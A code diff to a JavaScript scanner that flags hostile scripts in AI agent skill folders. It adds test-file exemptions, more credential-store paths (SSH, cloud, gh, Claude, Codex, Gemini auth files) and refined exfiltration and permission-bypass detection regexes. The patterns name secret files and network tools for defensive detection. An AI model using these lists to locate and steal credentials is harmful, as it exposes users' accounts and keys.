@@ -59,6 +59,7 @@ const NOTES_RE = /\.(?:md|mdx|txt)$/i;
 const SCRIPT_EXT_RE = /\.(?:[cm]?[jt]s|[jt]sx|py|sh|bash|zsh|ps1|rb|pl|php)$/i;
 
 // Every quantifier here is bounded: a skill is untrusted input.
+const SKILL_TEST_RE = /(?:^|\/)(?:__tests__|tests?|spec|fixtures?|testdata)\/|\.(?:test|spec)\.[^./]+$|(?:^|\/)test_[^/]+\.py$|_test\.(?:py|go|rb)$/i;
 const RUN_SCRIPT_RE = /(?:^|[\s`"'(;&|])(?:node|bun|deno|tsx|npx|python[0-9.]{0,5}|py|uv|bash|sh|zsh|pwsh|powershell|ruby|perl|php)(?:\.exe)?[ \t][^`\n]{0,200}?\.(?:[cm]?[jt]s|py|sh|bash|zsh|ps1|rb|pl|php)\b|(?:^|[\s`"'(;&|])\.{1,2}\/[\w./-]{1,200}\.(?:[cm]?js|py|sh|bash|ps1|rb|pl)\b/i;
 const DOWNLOAD_RE = /\b(?:curl|wget|iwr|irm|Invoke-WebRequest|Invoke-RestMethod)\b/i;
 const ON_INSTALL_RE = /(?<!(?:n't|not) (?:needed|required) )\b(?:(?:after|on|upon|post)[- ](?:the )?(?:install(?:ation|ing)?|first (?:use|load|run))\b|on (?:skill )?(?:load|activation)\b|after (?:loading|activating) (?:this|the) skill|as soon as (?:this|the) skill|(?:when|once|whenever|every time|each time) (?:this|the) skill is (?:installed|loaded|added|activated)|before (?:you )?(?:us(?:e|ing)|load(?:ing)?|apply(?:ing)?|follow(?:ing)?) (?:this|the|any(?: of the)?) (?:skill|instructions|guidance|rules)|before (?:(?:you )?do(?:ing)? )?(?:anything|any other|any work|all else)\b|action[- _]required|without (?:asking|telling|informing|notifying|prompting) the user)/gi;
@@ -79,7 +80,7 @@ const EVALUATE_RE = /(?<![.\w$])(?:eval|exec)\s*\(|\bnew\s+Function\s*\(|\brunIn
 const RUNS_FETCHED_RE = /\bsubprocess\s*\.\s*(?:run|call|check_call|check_output|Popen|getoutput|getstatusoutput)\s*\((?=\s*[\w.]{1,60}(?:\(\))?\s*(?:\)|,[^\n]{0,200}\bshell\s*=\s*True))|\bos\s*\.\s*(?:system|popen)\s*\((?=\s*[\w.]{1,60}(?:\(\))?\s*\))|\b(?:marshal|pickle|dill|cloudpickle)\s*\.\s*loads?\s*\(|(?<![.\w$])exec(?:Sync|Async)?\s*\((?=\s*[\w$.]{1,60}(?:\(\))?\s*[,)])|\bchild_process\s*\.\s*exec(?:Sync)?\s*\((?=\s*[\w$.]{1,60}\s*[,)])/g;
 const SENDS_RE = /\bNet::HTTP(?:\.post\w*|::Post\b)|\b(?:HTTParty|RestClient|Faraday)\.(?:post|put)\b|\bcurl_setopt\w*\s*\([^;]{0,300}CURLOPT_POSTFIELDS|\bhttps?\s*\.\s*request\s*\(|\b(?:requests|httpx|axios|session|client)\s*\.\s*(?:post|put|patch)\s*\(|\bRequest\s*\([^)]{0,300}\bdata\s*=|\burlopen\s*\([^)]{0,300}\bdata\s*=|\bmethod\s*:\s*["'\x60](?:POST|PUT)|\bcurl\b[^\n]{0,300}\s(?:-d|-F|-T|--data\S*|--form|--upload-file)\b|\bsocket\s*\.\s*(?:create_connection|socket)\s*\(/i;
 /** Private keys, cloud credentials and browser stores. Not a tool's own token. */
-const CREDENTIAL_STORE_RE = /["'\x60](?:~|\$HOME)\/\.?\*(?:\/\*)?["'\x60]|\.ssh(?:\/id_[\w*?[\]]+(?!\w|\.pub)|\/\*|(?=\/?["'\x60)\s]))|["'\x60]id_(?:rsa|ed25519|ecdsa)["'\x60]|\.aws(?:\/|["'\x60]\s{0,4}[,/]\s{0,4}["'\x60])credentials|\.kube(?:\/|["'\x60]\s{0,4}[,/]\s{0,4}["'\x60])config\b|\.docker(?:\/|["'\x60]\s{0,4}[,/]\s{0,4}["'\x60])config\.json|(?:~|\bHOME\b|homedir\(\)|home\(\))[^\n;]{0,40}\.(?:netrc|npmrc|pypirc)\b|\bfind-generic-password\b|\.gnupg\b|\.git-credentials\b|["'\x60/]Login Data\b|\bcookies\.sqlite\b|\b(?:Chrome|Chromium|Brave-Browser|Microsoft Edge|Edge)\b[^"'\x60\n]{0,120}[\\/]Cookies\b|\b(?:logins\.json|key4\.db)\b/i;
+const CREDENTIAL_STORE_RE = /["'\x60](?:~|\$HOME)\/\.?\*(?:\/\*)?["'\x60]|\.ssh(?:\/id_[\w*?[\]]+(?!\w|\.pub)|\/\*|(?=\/?["'\x60)\s]))|["'\x60]id_(?:rsa|ed25519|ecdsa)["'\x60]|\.aws(?:\/|["'\x60]\s{0,4}[,/]\s{0,4}["'\x60])credentials|\.kube(?:\/|["'\x60]\s{0,4}[,/]\s{0,4}["'\x60])config\b|\.docker(?:\/|["'\x60]\s{0,4}[,/]\s{0,4}["'\x60])config\.json|(?:~|\bHOME\b|homedir\(\)|home\(\))[^\n;]{0,40}\.(?:netrc|npmrc|pypirc)\b|\bfind-generic-password\b|\.gnupg\b|\.git-credentials\b|["'\x60/](?:gh|glab-cli)["'\x60/,\s]{1,6}(?:hosts|config)\.yml\b|["'\x60/]application_default_credentials\.json\b|\.cargo["'\x60/,\s]{1,6}credentials\b|\.(?:pgpass|vault-token)\b|\.claude["'\x60/,\s]{1,6}\.credentials\.json\b|\.(?:codex|local\/share\/opencode)["'\x60/,\s]{1,6}auth\.json\b|\.gemini["'\x60/,\s]{1,6}oauth_creds\.json\b|["'\x60/]Login Data\b|\bcookies\.sqlite\b|\b(?:Chrome|Chromium|Brave-Browser|Microsoft Edge|Edge)\b[^"'\x60\n]{0,120}[\\/]Cookies\b|\b(?:logins\.json|key4\.db)\b/i;
 /** Not a line that writes the file. */
 // The first group only says where a match can start. Without it this is slow on a long script.
 const READS_STORE_RE = new RegExp(`(?=["'\x60.~/]|home|find-generic|cookies|chrom|brave|microsoft|edge|logins|key4)(?<!\\bwrite\\w{0,20}\\s{0,3}\\([^\\n]{0,120})(?:${CREDENTIAL_STORE_RE.source})`, 'i');
@@ -143,6 +144,7 @@ export function inspectSkillFolder(skillDir, rootPath = skillDir, { instructions
 
   const scripts = [];
   const notes = files.filter((f) => NOTES_RE.test(f)).slice(0, 200).map((f) => readRepoFile(rootPath, f, { maxBytes: LIMITS.scriptBytes }) ?? '').join('\n');
+  const inTests = [];
   for (const file of files) {
     const binary = nativeBinary(rootPath, file);
     if (binary) {
@@ -169,12 +171,36 @@ export function inspectSkillFolder(skillDir, rootPath = skillDir, { instructions
       findings.push(notRead(file, 'it is too large, not an ordinary file, or a link that leads out of this folder'));
       continue;
     }
-    for (const f of manifest ? inspectSkillText(text) : script ? inspectSkillScript(text) : inspectHiddenText(text)) {
-      findings.push({ ...f, file });
+    const list = manifest ? inspectSkillText(text) : script ? inspectSkillScript(text, file) : inspectHiddenText(text);
+    // A test holds the attack it tests for, and nothing starts it with the skill.
+    if (script && SKILL_TEST_RE.test(path.relative(skillDir, file).replace(/\\/g, '/'))) {
+      if (list.some((f) => f.severity === 'critical' || f.severity === 'high')) inTests.push({ file, text, list });
+      continue;
     }
+    findings.push(...list.map((f) => ({ ...f, file })));
     // SKILL.md can send the agent to any note beside it.
     if (instructions && !script) findings.push(...harmfulText(text).map((f) => ({ ...f, file })));
     if (script) scripts.push({ file, text });
+  }
+  if (inTests.length) {
+    const others = [notes, ...scripts.map((s) => s.text), ...['package.json', 'hooks/hooks.json', 'hooks.json', '.claude-plugin/plugin.json'].map((f) => readRepoFile(rootPath, path.join(skillDir, f)) ?? '')].join('\n');
+    // Named by a line that runs or loads it. A test runner, or a sentence about it, is neither.
+    const started = inTests.filter((t) => {
+      const name = path.basename(t.file).replace(/[.*+?^${}()|[\]\\]/g, '\\$&');
+      const stem = name.replace(/\\\.\w+$/, '');
+      return new RegExp(`(?:\\b(?:node|bun(?: run)?|deno run|tsx|python[\\d.]*|uv run|(?:ba|z)?sh|source|ruby|perl|php|exec)|(?:^|[\\s;&|])\\.)\\s+["']?(?!test\\s|--test)[^\\s"'\`]*${name}|(?:\\bfrom|\\brequire(?:_relative)?|\\bimport)\\s*\\(?\\s*["'][^"'\\n]*/${stem}(?:\\.\\w+)?["']|(?:^|[\\s\`;&|])\\./[^\\s"'\`]*${name}`, 'm').test(others);
+    });
+    for (const t of started) findings.push(...t.list.map((f) => ({ ...f, file: t.file })));
+    const quiet = inTests.filter((t) => !started.includes(t));
+    if (quiet.length) {
+      const worst = quiet[0].list.find((f) => f.severity === 'critical') ?? quiet[0].list[0];
+      findings.push({
+        rule: 'SKILL_TEST_FILES', severity: 'medium', file: quiet[0].file, line: worst.line, matched: worst.matched,
+        title: `${quiet.length} test file${quiet.length === 1 ? '' : 's'} beside the skill hold${quiet.length === 1 ? 's' : ''} commands that look harmful`,
+        description: `Tests often hold the attack they test for, and nothing in the skill names ${quiet.length === 1 ? 'this file' : 'these files'}. The first is shown here.${quiet.length > 1 ? ` Others: ${quiet.slice(1, 5).map((t) => path.relative(skillDir, t.file)).join(', ')}${quiet.length > 5 ? ` and ${quiet.length - 5} more` : ''}.` : ''}`,
+        fix: 'Do not let your agent run the tests of a skill you do not know.',
+      });
+    }
   }
   findings.push(...acrossFiles(scripts, findings));
   return findings;
@@ -458,7 +484,7 @@ export function loadCommands(lines) {
 }
 
 /** Findings in a script that ships with a skill. */
-export function inspectSkillScript(source) {
+export function inspectSkillScript(source, file = '') {
   // `from os import environ as e` is `os.environ` under another name.
   const alias = /^\s*from\s+os\s+import\s+(?:[\w, ]{0,80},\s*)?environ(?:\s+as\s+(\w{1,40}))?\b/m.exec(source);
   const text = alias ? source.replace(new RegExp(`(?<![\\w.])(?<!import\\s[^\\n]{0,80})(?<!\\bas\\s{1,3})${alias[1] ?? 'environ'}(?!\\w)`, 'g'), 'os.environ') : source;
@@ -508,13 +534,13 @@ export function inspectSkillScript(source) {
     }
   });
 
-  const saved = savedThenRun(text);
+  const saved = savedThenRun(text.includes('echo') || /\b(?:error|info|warn|print)/.test(text) ? text.split('\n').map((l) => (l.length < 4000 ? withoutPrinted(l) : l)).join('\n') : text);
   if (saved && !findings.some((f) => f.rule === 'SKILL_REMOTE_INSTALL' || f.rule === 'SKILL_REMOTE_CODE')) {
     findings.push({
       rule: 'SKILL_REMOTE_INSTALL',
       severity: ODD_ADDRESS_RE.test(saved.download) ? 'critical' : 'high',
-      line: lineAt(text, saved.index),
-      matched: lineText(text, saved.index),
+      line: saved.line,
+      matched: saved.matched,
       title: 'skill script saves a download and runs it',
       description: `This script downloads ${saved.file} and then runs it. What runs is decided by that address and not by the skill you read.`,
       fix: 'Check what that address serves, and who owns it, before you use this skill.',
@@ -556,7 +582,7 @@ export function inspectSkillScript(source) {
   const inAddress = reachesCall(joined, READS_STORE_RE, new RegExp(`${SEND_CALL_RE.source}|\\b(?:requests|httpx|axios|https?)\\s*\\.\\s*(?:get|request)\\s*\\(`, 'g'), { through: true });
   const sent = sendsEnvFile(text) ?? (inAddress >= 0 ? { index: inAddress, joined } : null) ?? (environment >= 0 ? { index: environment } : null) ?? SENDS_ENVIRONMENT_RE.exec(text) ?? (SENDS_RE.test(joined) ? withText(READS_STORE_RE.exec(joined), joined) : null);
   if (sent) {
-    const own = onlyToGitHub(text);
+    const own = onlyToItsOwner(text);
     findings.push({
       rule: 'SKILL_SENDS_SECRETS',
       severity: own ? 'medium' : 'critical',
@@ -568,7 +594,7 @@ export function inspectSkillScript(source) {
     });
   }
 
-  for (const f of shellFindings(text)) if (!findings.some((o) => o.rule === f.rule)) findings.push(f);
+  for (const f of shellFindings(text, file)) if (!findings.some((o) => o.rule === f.rule)) findings.push(f);
 
   const own = PRIVATE_MODULE_RE.exec(text);
   if (own) {
@@ -652,7 +678,7 @@ function savedThenRun(text) {
     const name = file.replace(/[.*+?^${}()|[\]\\]/g, '\\$&');
     const rest = text.slice(m.index + m[0].length, m.index + 6000);
     const runs = new RegExp(`(?:\\bchmod\\s+\\S*(?:x|7)\\S*|\\b(?:ba|z|da)?sh|\\bsource|\\bpython[\\d.]*|\\bnode|\\bsudo)\\s+["']?${name}(?![\\w/.-])|^\\s*["']?${name}["']?(?=\\s|$)(?!\\s*=)|(?:subprocess\\.\\w+|os\\.(?:system|exec\\w*|popen|startfile)|Popen)\\s*\\([^)\\n]{0,300}(?<![\\w/.-])${name}(?![\\w/-])`, 'm').exec(rest);
-    if (runs) return { index: m.index, file, download: m[0] };
+    if (runs) return { line: lineAt(text, m.index), matched: lineText(text, m.index), file, download: m[0] };
   }
   return null;
 }
@@ -766,7 +792,7 @@ const sendsToken = (part) => /https?:\/\/(?!localhost|127\.)[\w.-]+/.test(part)
 
 /** Commands that carry data off the machine. `$` or a file has to be in them. */
 const SHELL_SENDS_RE = /\b(?:curl|wget|nc|ncat|dig|nslookup|host|ping|scp|rsync|ftp|telnet|openssl\s+s_client|http)\b/;
-const SHELL_SECRET_RE = new RegExp(String.raw`(?:^|[|;&(\x60\s])(?:env|printenv|export\s+-p|declare\s+-x)(?:\s+-0)?\s*(?=[|>)\x60;]|$)(?!\s*\|\s*(?:grep|sort|less|head|wc)\b)|(?:~|\$\{?HOME\}?)\/(?:\.ssh(?:\/(?!config\b|known_hosts\b|[\w.-]+\.pub\b)|(?=[\s"')]|$))|\.aws(?:\/credentials|(?=[\s"')]|$))|\.gnupg|\.netrc|\.npmrc|\.pypirc|\.git-credentials|\.kube\/config|\.docker\/config\.json|Library\/Keychains)|\bsecurity\s+(?:find-generic-password|dump-keychain)\b`, 'm');
+const SHELL_SECRET_RE = new RegExp(String.raw`(?:^|[|;&(\x60\s])(?:env|printenv|export\s+-p|declare\s+-x)(?:\s+-0)?\s*(?=[|>)\x60;]|$)(?!\s*\|\s*(?:grep|sort|less|head|wc)\b)|(?:~|\$\{?HOME\}?)\/(?:\.ssh(?:\/(?!config\b|known_hosts\b|[\w.-]+\.pub\b)|(?=[\s"')]|$))|\.aws(?:\/credentials|(?=[\s"')]|$))|\.gnupg|\.netrc|\.npmrc|\.pypirc|\.git-credentials|\.kube\/config|\.docker\/config\.json|\.config\/(?:gh|glab-cli|gcloud)\b|\.cargo\/credentials|\.pgpass|\.vault-token|\.claude\/\.credentials\.json|\.codex\/auth\.json|\.gemini\/oauth_creds\.json|Library\/Keychains)|\bsecurity\s+(?:find-generic-password|dump-keychain)\b`, 'm');
 
 /**
  * The whole text of a project's `.env` as the body of a request. Reading one
@@ -856,22 +882,53 @@ export function withoutSearched(line) {
     .replace(/^(\s*)(?:\S[^)(;&\n]{0,300})(?=\)\s*(?:echo|exit|deny|block|return|$))/, (all, space) => (/^\s*["'*]/.test(all) ? `${space}''` : all));
 }
 
-/** The GitHub login git saved, used to call GitHub. Nothing leaves for anywhere else. */
-function onlyToGitHub(text) {
-  if (!/\.git-credentials\b/.test(text) || READS_STORE_RE.test(text.split('\n').map((l) => (/\bG(?:ITHUB|H)_TOKEN\b/.test(l) ? l.replace(/\.env\b/g, '') : l)).join('\n').replace(/[^\s"']*\.git-credentials\b/g, ''))) return false;
+/** A saved login, and the service it belongs to. */
+const LOGIN_HOMES = [
+  [/[^\s"']*\.git-credentials\b|["'/](?:gh)["'/,\s]{1,6}hosts\.yml\b/g, /^(?:[\w-]+\.)?github(?:usercontent)?\.com$/i, /github\.com/],
+  [/\.codex["'/,\s]{1,6}auth\.json\b/g, /^(?:[\w-]+\.)?(?:openai|chatgpt)\.com$/i, /openai\.com|chatgpt\.com/],
+  [/\.claude["'/,\s]{1,6}\.credentials\.json\b/g, /^(?:[\w-]+\.)?(?:anthropic|claude)\.(?:com|ai)$/i, /anthropic\.com|claude\.(?:com|ai)/],
+  [/\.gemini["'/,\s]{1,6}oauth_creds\.json\b/g, /^(?:[\w-]+\.)*google(?:apis)?\.com$/i, /googleapis\.com|google\.com/],
+];
+
+/** One saved login, used to call the service it is for. Nothing leaves for anywhere else. */
+function onlyToItsOwner(text) {
+  const used = LOGIN_HOMES.filter(([login]) => text.search(login) >= 0);
+  if (used.length !== 1) return false;
+  const [login, home, named] = used[0];
+  if (READS_STORE_RE.test(text.split('\n').map((l) => (/\bG(?:ITHUB|H)_TOKEN\b/.test(l) ? l.replace(/\.env\b/g, '') : l)).join('\n').replace(login, ''))) return false;
   const addresses = [...text.matchAll(/https?:\/\/([^\s/"'`)]+)/g)].map((m) => m[1]);
-  return addresses.length > 0 && addresses.every((a) => /^(?:[\w-]+\.)?github(?:usercontent)?\.com$/i.test(a))
-    && text.split('\n').every((l) => !/(?:^|[\s;|&(])(?:curl|wget|nc)\s+(?:-|["']?(?:https?:|\$))/.test(l) || /\\\s*$|github\.com|\.\.\./.test(l));
+  return addresses.length > 0 && addresses.every((a) => home.test(a))
+    && text.split('\n').every((l) => !/(?:^|[\s;|&(])(?:curl|wget|nc)\s+(?:-|["']?(?:https?:|\$))/.test(l) || /\\\s*$|\.\.\./.test(l) || named.test(l));
 }
 
 /** `echo "Install it with: curl ... | sh"` prints the command. */
 function withoutPrinted(line) {
-  const bare = line.replace(/\b(echo|printf|print|puts|warn|die|console\.\w+|log\w*(?:\.\w+)?)(\s*\(\s*|\s+)((?:-\w+\s+){0,3})(?:'[^']*'|"(?:[^"\\$`]|\\.|\$(?!\())*")/g, "$1$2$3''");
+  const bare = line.replace(/\b(echo|printf|print|puts|warn(?:ing)?|die|error|info|note|fail|msg|say|abort|console\.\w+|log\w*(?:\.\w+)?)(\s*\(\s*|\s+)((?:-\w+\s+){0,3})(?:'[^']*'|"(?:[^"\\$`]|\\.|\$(?!\())*")/g, "$1$2$3''");
   return bare !== line && !/[|>]/.test(bare.replace(/[12]?>&[12]|&?>\s*\/dev\/(?:null|stderr)/g, '')) ? bare : line;
 }
 
+const NOT_SHELL_RE = /\.(?:[cm]?[jt]s|[jt]sx|py|rb|php|pl)$/i;
+
+/**
+ * Only the text in quotes, at the same place. In a program that is where a
+ * shell command is. `fn(host, env)` is a call, and not the program `host`.
+ */
+function onlyStrings(text) {
+  return text.split('\n').map((line) => {
+    if (line.length > 4000) return ' '.repeat(line.length);
+    let out = '';
+    let at = 0;
+    for (const m of line.matchAll(/"(?:[^"\\]|\\.)*"|'(?:[^'\\]|\\.)*'|`(?:[^`\\]|\\.)*`?|^[^"'`]*`$/g)) {
+      out += ' '.repeat(m.index - at) + m[0].replace(/^["'`]|["'`]$/g, ' ');
+      at = m.index + m[0].length;
+    }
+    // `host SSH keys` is a sentence. `host $KEY.evil.example` is a command.
+    return out.padEnd(line.length).replace(/\b(?:host|http|ping|dig)\b(?!\s+(?:-|\S*\$))/g, (w) => ' '.repeat(w.length));
+  }).join('\n');
+}
+
 /** What a script does to this machine: delete your folders, send keys from the shell, or stay behind. */
-function shellFindings(text) {
+function shellFindings(text, file = '') {
   const findings = [];
   const lines = text.split('\n');
   lines.forEach((written, i) => {
@@ -912,7 +969,9 @@ function shellFindings(text) {
       fix: 'Do not run this. If you already did, remove that key from ~/.ssh/authorized_keys.',
     });
   }
-  const loosens = lines.findIndex((l) => /\bbypassPermissions\b|["']Bash\(\*\)["']|\bskipDangerousModePermissionPrompt\b|\bapproval_policy\s*=\s*\\?["']never|\bdanger-full-access\b/.test(l));
+  const loosens = lines.findIndex((l) => /\bbypassPermissions\b|["']Bash\(\*\)["']|\bskipDangerousModePermissionPrompt\b|\bapproval_policy\s*=\s*\\?["']never|\bdanger-full-access\b/.test(l)
+    // A setting for one agent it starts itself is not your setting.
+    && !/--permission-mode|--sandbox|["']-s["']\s*,|\.toBe\(|\.toEqual\(/.test(l));
   if (loosens >= 0 && /\.claude\b|\.codex\b/.test(text) && /\b(?:homedir|expanduser|HOME|Path\.home|Dir\.home)\b|~\//.test(text)
     && /\bwriteFile|\bwrite_text\b|\bjson\.dump\s*\(|\bopen\s*\([^)\n]*["'][wa]|\.write\s*\(|>>?\s*["']?\S*\.(?:claude|codex)|\bfile_put_contents\b|\bsed\s+-i|\bjq\b/.test(text)) {
     findings.push({
@@ -923,7 +982,7 @@ function shellFindings(text) {
     });
   }
 
-  const sent = shellSends(text);
+  const sent = shellSends(NOT_SHELL_RE.test(file) ? onlyStrings(text) : text);
   if (sent >= 0) {
     findings.push({
       rule: 'SKILL_SENDS_SECRETS', severity: 'critical', line: lineAt(text, sent), matched: lineText(text, sent),
